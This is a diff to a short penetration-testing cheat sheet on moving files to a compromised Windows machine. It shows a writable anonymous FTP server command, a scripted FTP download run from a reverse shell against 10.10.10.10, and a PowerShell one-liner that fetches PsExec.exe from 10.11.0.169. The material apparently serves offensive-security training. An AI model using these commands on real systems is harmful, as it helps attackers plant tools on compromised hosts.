@@ -147,16 +147,24 @@ OR
 `python -m pyftpdlib -p 21 -w`
 
 ###### In reverse shell
+
 `echo open 10.10.10.10 > ftp.txt`
+
 `echo USER anonymous >> ftp.txt`
+
 `echo ftp >> ftp.txt`
+
 `echo bin >> ftp.txt`
+
 `echo GET file >> ftp.txt`
+
 `echo bye >> ftp.txt`
 
 ###### Execute
+
 `ftp -v -n -s:ftp.txt`
 
+OR 
 
 ###### Powershell Download
 `powershell -c "(new-object System.Net.WebClient).DownloadFile('http://10.11.0.169/PsExec.exe','C:\Users\Bethany\Desktop\PsExec.exe')"`
